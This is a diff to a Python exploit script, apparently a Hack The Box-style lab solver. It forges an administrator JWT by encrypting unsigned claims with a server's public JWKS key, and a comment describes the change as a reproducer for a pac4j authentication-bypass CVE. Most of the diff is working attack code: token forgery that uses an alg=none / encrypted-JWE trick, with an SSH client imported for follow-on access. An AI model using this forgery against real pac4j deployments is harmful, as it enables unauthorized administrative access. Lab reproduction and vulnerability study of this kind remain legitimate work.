@@ -1,5 +1,4 @@
 #!/usr/bin/env python3
-import base64
 import json
 import os
 import shutil
@@ -11,7 +10,7 @@ from pathlib import Path
 
 import paramiko
 import requests
-from jwcrypto import jwk, jwe
+from jwcrypto import jwk, jwt
 
 TARGET = os.environ.get("TARGET", "http://127.0.0.1:8080").rstrip("/")
 SSH_HOST = os.environ.get("SSH_HOST", "127.0.0.1")
@@ -40,10 +39,6 @@ def request(method, path, token=None, **kwargs):
     return requests.request(method, TARGET + path, headers=headers, timeout=TIMEOUT, **kwargs)
 
 
-def b64url(data):
-    return base64.urlsafe_b64encode(data).rstrip(b"=").decode("ascii")
-
-
 def forge_admin_token():
     response = request("GET", "/api/auth/jwks")
     require(response.status_code == 200, "public JWKS endpoint is available")
@@ -70,18 +65,20 @@ def forge_admin_token():
         "exp": int((now + timedelta(hours=24)).timestamp()),
     }
 
-    # Original HTB structure: compact alg=none PlainJWT with an empty
-    # signature segment, then the entire PlainJWT string is encrypted as JWE.
-    inner_header = b64url(json.dumps({"alg": "none"}, separators=(",", ":")).encode())
-    inner_payload = b64url(json.dumps(claims, separators=(",", ":")).encode())
-    plain_jwt = inner_header + "." + inner_payload + "."
-
-    encrypted = jwe.JWE(
-        plaintext=plain_jwt.encode(),
-        protected=json.dumps({"alg": "RSA-OAEP-256", "enc": "A256GCM", "cty": "JWT"}),
-        recipient=public_key,
+    # CVE-2026-29000 reproducer: raw JSON claims are encrypted as JWE
+    # plaintext. Do not wrap them in a compact PlainJWT; pac4j's vulnerable
+    # profile creation path parses the decrypted payload as a JSON object.
+    encrypted = jwt.JWT(
+        header={
+            "alg": "RSA-OAEP-256",
+            "enc": "A256GCM",
+            "cty": "JWT",
+            "kid": key_data.get("kid", "enc-key-1"),
+        },
+        claims=json.dumps(claims, separators=(",", ":")),
     )
-    return encrypted.serialize(compact=True)
+    encrypted.make_encrypted_token(public_key)
+    return encrypted.serialize()
 
 
 def check_public_business():
